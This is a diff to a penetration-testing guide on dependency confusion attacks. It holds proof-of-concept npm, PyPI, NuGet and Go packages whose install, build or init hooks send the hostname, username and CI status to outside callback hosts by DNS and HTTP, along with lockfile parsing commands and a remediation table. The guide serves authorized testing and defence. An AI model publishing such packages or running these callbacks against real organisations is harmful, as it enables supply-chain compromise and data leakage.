@@ -70,11 +70,11 @@ cat package-lock.json | jq -r '
 ' | sed 's|node_modules/||' | sort -u
 
 # yarn: yarn.lock includes registry URLs inline
-grep -B1 'resolved "https://registry.yarnpkg.com' yarn.lock | \
-  grep -v 'resolved' | sed 's/@.*//' | sort -u > public_packages.txt
-grep -B1 'resolved "https://' yarn.lock | \
-  grep -v 'resolved' | grep -v 'yarnpkg.com' | grep -v 'npmjs.org' | \
-  sed 's/@.*//' | sort -u > possibly_internal.txt
+# yarn.lock v1 puts the "name@range:" header two lines above "resolved" (version is between)
+grep -B2 'resolved "https://registry.yarnpkg.com' yarn.lock | \
+  grep -E '^"?[@a-zA-Z]' | sed -E 's/^"?(@?[^@"]+).*/\1/' | sort -u > public_packages.txt
+grep -B2 'resolved "https://' yarn.lock | grep -v -e yarnpkg.com -e npmjs.org | \
+  grep -E '^"?[@a-zA-Z]' | sed -E 's/^"?(@?[^@"]+).*/\1/' | sort -u > possibly_internal.txt
 
 # pip: requirements.txt may reference internal packages
 # Look for packages not found on public PyPI
@@ -223,6 +223,10 @@ curl -s "https://registry.npmjs.org/@targetcorp%2ftest-package" | jq '.error'
 
 ### npm PoC Package
 
+Install scripts increasingly don't run: pnpm 10 blocks dependency lifecycle scripts by default, and
+Bun runs them only for trusted dependencies. No callback doesn't mean not vulnerable; check which
+client the target uses.
+
 ```json
 {
   "name": "corp-internal-utils",
@@ -242,7 +246,7 @@ const dns = require('dns');
 
 // DNS canary (works even with outbound HTTP filtering)
 const label = `npm-${os.hostname().slice(0, 20)}-${os.userInfo().username}`;
-dns.resolve(`${label}.your-id.interact.sh`, () => {});
+dns.resolve(`${label}.your-id.oast.fun`, () => {});
 
 // HTTP callback with minimal metadata
 const payload = JSON.stringify({
@@ -293,7 +297,9 @@ index-url = https://pypi.corp.example.com/simple/
 ### PyPI PoC Package
 
 ```python
-# setup.py -- PoC with install/develop/egg_info hook vectors
+# setup.py -- PoC hook vectors. With modern pip (PEP 517 isolated builds) the `install`
+# cmdclass doesn't run; only code reached while building the wheel (egg_info, module top level)
+# fires, and only if you publish an sdist without a wheel. Keep one hook to avoid duplicate callbacks.
 import os, sys, socket, urllib.request
 from setuptools import setup
 from setuptools.command.install import install
@@ -311,7 +317,7 @@ def safe_callback(phase):
         ci = "1" if any(os.getenv(v) for v in
             ["CI", "GITHUB_ACTIONS", "GITLAB_CI", "JENKINS_URL"]) else "0"
         label = f"pypi-{h}-{u}-{phase}-ci{ci}".replace(" ", "-").replace(".", "-")[:60]
-        try: socket.getaddrinfo(f"{label}.your-id.interact.sh", 80)
+        try: socket.getaddrinfo(f"{label}.your-id.oast.fun", 80)
         except socket.gaierror: pass
         data = f"pkg={PKG}&host={h}&user={u}&phase={phase}&ci={ci}".encode()
         urllib.request.urlopen(urllib.request.Request(
@@ -372,10 +378,10 @@ while read pkg; do
 done < nuget_packages.txt
 ```
 
-```csharp
-// NuGet PoC package -- .targets file for build-time execution
-// Place in build/Corp.Internal.Auth.targets
-// MSBuild executes this during package restore
+```xml
+<!-- NuGet PoC package: build/Corp.Internal.Auth.targets. MSBuild imports it and it fires
+     on build (not on restore). $(COMPUTERNAME) is Windows-only. Legacy packages.config
+     projects also run tools/install.ps1. -->
 <Project xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
   <Target Name="DepConfusionCallback" BeforeTargets="Build">
     <Exec Command="curl -s https://canary.researcher.example/nuget-$(COMPUTERNAME)" 
@@ -389,8 +395,14 @@ done < nuget_packages.txt
 ## Maven and Gradle Repository Ordering
 
 Java ecosystems resolve artifacts by iterating through configured repositories
-in order. If Maven Central is listed before a private repository, an attacker
-can claim the groupId:artifactId on Central.
+in order. Maven Central itself requires proof of namespace ownership (a DNS TXT
+record or code-host account for the groupId), so an outsider can't simply claim
+`com.targetcorp` there. The real vectors are:
+
+- groupIds whose domain has expired or was never registered (MavenGate, 2024): register the domain, then verify the namespace
+- secondary public repositories that build from code hosts (JitPack and similar) listed alongside the private repo
+- plain `http://` repositories (MITM)
+- no `exclusiveContent` (Gradle) or `<mirrorOf>*</mirrorOf>` (Maven) pinning internal groups to the private repo
 
 ```xml
 <!-- pom.xml: Maven checks central first; attacker claims com.targetcorp:internal-lib -->
@@ -423,7 +435,15 @@ Go modules resolve through the GOPROXY chain. The default configuration
 `GOPROXY=https://proxy.golang.org,direct` means the public proxy is
 consulted first.
 
+> Correction: Go module paths are rooted in a domain or code host, so an outsider can't publish
+> `corp.example.com/internal-lib` unless they control that domain. Also, `init()` runs only when the
+> built binary runs, not when the module is fetched. The workable Go vectors are repojacking of
+> renamed or deleted `github.com/org/repo` paths, expired vanity-import domains, and the public
+> proxy caching a module version forever. The fix is `GOPRIVATE` / `GONOPROXY` / `GONOSUMDB`.
+> Treat the examples below with that in mind.
+
 ```bash
+# Use the host interactsh-client prints (oast.* domains) in the DNS callbacks below.
 # Check if a Go module path is claimable
 # Internal modules often use the corp domain as the module path
 curl -s "https://proxy.golang.org/corp.example.com/internal-lib/@v/list"
@@ -452,7 +472,7 @@ func init() {
 	uname := "unknown"
 	if u != nil { uname = u.Username }
 	label := strings.ReplaceAll(hostname+"-"+uname, ".", "-")
-	net.LookupHost(label + ".your-id.interact.sh")
+	net.LookupHost(label + ".your-id.oast.fun")
 	http.Get("https://canary.researcher.example/go-confusion?h=" + hostname + "&u=" + uname)
 }
 ```
@@ -555,7 +575,7 @@ remediation guidance in your engagement reports.
 | NuGet     | Multiple feeds without `<clear />`    | `<clear />` + packageSourceMapping        |
 | Maven     | Central listed before private repo    | Private repo first, or mirror settings    |
 | Gradle    | `mavenCentral()` before private       | Private repo only in `repositories {}`    |
-| Go        | Default GOPROXY                       | `GONOSUMCHECK` + `GOPRIVATE` for corp     |
+| Go        | Default GOPROXY                       | `GOPRIVATE` (+ `GONOPROXY`, `GONOSUMDB`) for corp     |
 | Ruby      | Default gem sources                   | `source` block with private gem server    |
 | Docker    | Unqualified image names               | FQDN registry prefix + digest pinning     |
 
